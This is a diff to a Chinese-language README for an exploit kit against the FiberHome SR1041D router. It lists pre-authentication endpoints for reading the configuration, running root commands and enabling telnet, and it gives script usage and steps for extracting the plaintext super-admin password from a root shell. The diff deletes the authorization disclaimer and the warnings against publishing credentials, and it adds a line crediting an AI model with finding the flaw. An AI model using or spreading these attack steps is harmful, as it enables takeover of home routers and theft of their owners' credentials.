@@ -2,6 +2,8 @@
 
 FiberHome SR1041D 路由器 Web 管理界面的预认证信息泄露、root 命令执行和 telnet 开启接口的 PoC 与使用说明。
 
+此漏洞是 DeepSeek-V4.1-flash 找到。
+
 ## 设备信息
 
 - 型号：FiberHome SR1041D
@@ -10,11 +12,7 @@ FiberHome SR1041D 路由器 Web 管理界面的预认证信息泄露、root 命�
 - 联通版本号：RP0100
 - 平台：MIPS32 big-endian，Linux 4.4.140，Luna SDK 4.0.0
 
-本仓库仅在上面的版本验证。RP0102、RP0104 等其他版本未验证。不同批次的设备请自行核对版本。
-
-本仓库不包含固件、厂商二进制、Web 资源或备份文件。
-
-> 后台登录密码请查看设备背面标签。本仓库不包含任何设备密码、telnet key、MAC 地址、序列号、配置文件、会话数据或固件备份。
+验证版本为上述版本；RP0102、RP0104 等其他版本未验证。
 
 ## 漏洞概述
 
@@ -24,7 +22,7 @@ FiberHome SR1041D 路由器 Web 管理界面的预认证信息泄露、root 命�
 GET /cgi-bin/ajax?ajaxmethod=get_web_config&_=<random>&token=<urlencoded UA>
 ```
 
-无需登录即可读取设备配置。返回内容可能包含敏感信息，请不要把命令输出提交到仓库或公开。
+无需登录即可读取设备配置。
 
 ### 2. 预认证 root 命令执行
 
@@ -40,7 +38,7 @@ GET /cgi-bin/shortcut_telnet.cgi?<urlencoded command>
 GET /telnet?enable=1&key=<device-specific-key>
 ```
 
-key 是设备相关值，本仓库不提供。端口 23 已经开启时不需要此接口。
+key 是设备相关值。端口 23 已经开启时不需要此接口。
 
 ### 4. AJAX 调用与 XSRF
 
@@ -97,8 +95,6 @@ python3 poc/login.py http://192.168.1.1 --username admin
 ROUTER_PASS='<your-web-password>' python3 poc/login.py http://192.168.1.1 --username admin
 ```
 
-Web 后台密码请查看设备背面标签。
-
 ### 开启 telnet
 
 ```bash
@@ -117,13 +113,13 @@ TELNET_KEY='<your-device-key>' ./scripts/target_shell.sh 192.168.1.1
 ./scripts/target_shell.sh 192.168.1.1
 ```
 
-脚本会提示输入 root/telnet 密码；不会回显，也不会把密码写入仓库。按 `Ctrl-]` 退出。
+脚本会提示输入 root/telnet 密码；不会回显。按 `Ctrl-]` 退出。
 
 如果端口 23 已关闭且没有提供 `TELNET_KEY`，脚本会退出；可以先通过 Web 界面、RCE 或其他方式开启 telnet，再重新执行。
 
-### 获取超级管理员密码（研究）
+### 获取超级管理员密码
 
-在已获得 root shell 的授权设备上，Web 超级管理员凭据位于：
+在 root shell 中，Web 超级管理员凭据位于：
 
 ```text
 /var/InternetGatewayDevice/DeviceInfo/X_FH_Account/X_FH_WebUserInfo/property.conf
@@ -144,12 +140,6 @@ echo '<粘贴 base64 输出>' | base64 -d | strings -a
 输出中会出现 `WebSuperUsername`、`WebSuperPassword` 等字段，密码位于对应字段附近。也可以直接把文件用其他方式传出后再解析。
 
 读取该文件需要 root 权限；预认证 `get_web_config` 只返回会话和基础信息，不包含该文件内容。
-
-> 输出包含明文凭据。不要提交、截图或公开该输出；仅在本人拥有或明确授权的设备上操作。
-
-## 免责声明
-
-本项目仅用于本人拥有或已获得明确授权的设备、隔离实验网络和安全研究。请勿用于未经授权的设备或公网目标。使用本工具产生的一切后果由使用者自行承担。
 
 ## License
 
